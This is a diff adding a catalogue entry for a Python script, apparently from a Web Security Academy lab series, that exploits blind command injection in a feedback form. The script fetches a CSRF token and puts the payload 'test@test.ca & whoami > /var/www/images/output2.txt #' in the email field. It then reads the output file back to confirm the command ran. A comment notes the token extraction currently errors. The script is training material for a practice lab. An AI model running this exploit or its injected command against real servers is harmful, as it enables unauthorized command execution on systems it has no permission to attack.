@@ -1,0 +1,19 @@
+id: wsa/command-injection/lab-03/command-injection-lab-03.py
+title: command-injection-lab-03.py
+category: Payloads
+tool: null
+vuln_class: Command Injection
+tags:
+- wsa
+- command-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: command-injection/lab-03/command-injection-lab-03.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/command-injection/lab-03/command-injection-lab-03.py
+source_license: GPL-3.0-or-later
+upstream_hash: 042dcef3d180ff1fc81fa7d055003a662804e0310c8ab7c62a9d4fc3ca66216a
+ingest_hash: 6e50a3377462bfeed17cb48402df9f251f9af65d6c5e473c11bada25df812a95
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# command-injection-lab-03.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\n\n# Script is currently unsucessfull see comments on lines 24 - 26\n# use BeautifulSoup to extract the CSRF from the previou srequest and use it in the current one.\nfrom bs4 import BeautifulSoup\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\n# Run requests through BurpSuite first and app responses will be sent to Burp\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\n\n# Obtaining the csrf token from the GET /feedback request in burp's repeater.\ndef get_csrf_token(s,url):\n    feedback_path = '/feedback/submit'\n    r = s.get(url + feedback_path, verify=False, proxies=proxies)\n    soup = BeautifulSoup(r.text, 'html.parser')\n    # the csrf value is found in the response of the GET /feedbak request.\n    csrf = soup.find(\"input\")['value']\n    return csrf\n    # Error: \n    # csrf = soup.find(\"input\")['value']\n    # TypeError: 'NoneType' object is not subscriptable\n\n# Write this one second\ndef exploit_command_injection(s, url):\n    \"\"\" setting the feedback path, the command injection\n        extracting the CSRF token\n        setting the values for the data variable\n        sending the request to the server\n    \"\"\"\n    # the feed back path below taken from the request in repeater.\n    submit_feedback_path = '/feedback/submit'\n    command_injection = 'test@test.ca & whoami > /var/www/images/output2.txt #'\n\n    # Extract the CSRF token which is taken from the request in Byrp's repeater.\n    # line below interfaces with the get_csrf_token() function above.\n    csrf_token = get_csrf_token(s, url)\n\n    # seting data variable\n    # and sending the requests.\n    data = {'csrf': csrf_token, 'name': 'test', 'email': command_injection, 'subject': 'test', 'message': 'test'}\n    res = s.post(url + submit_feedback_path, data=data, verify=False, proxies=proxies)\n    print(\"(+) Verifying if command injection exploit worked...\")\n\n    # verify command injection: does the output file exist?\n    file_path = '/image?filename=output2.txt'\n    res2 = s.get(url + file_path, verify=False, proxies=proxies)\n\n    # A 200 response code means the command injection worked.\n    if (res2.status_code == 200):\n        print(\"(+) Command injection successful!\")\n        print(\"(+) The following is the content of the command: \" + res2.text)\n    else:\n        print(\"(-) Command injection was not successful.\")\n\n\n# High level overview.\n# Creating the main function first. Says what the script is doing\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n\n    url = sys.argv[1]\n    print(\"(+) Exploiting blind command injection in email field...\")\n\n    # Use the session object to persist the session and extract the CSRF token\n    # from the feedback page before using it in a page vulnerable to cmd injection.\n    s = requests.Session()\n    exploit_command_injection(s, url)\n\n\nif __name__ == \"__main__\":\n    main()\n```"
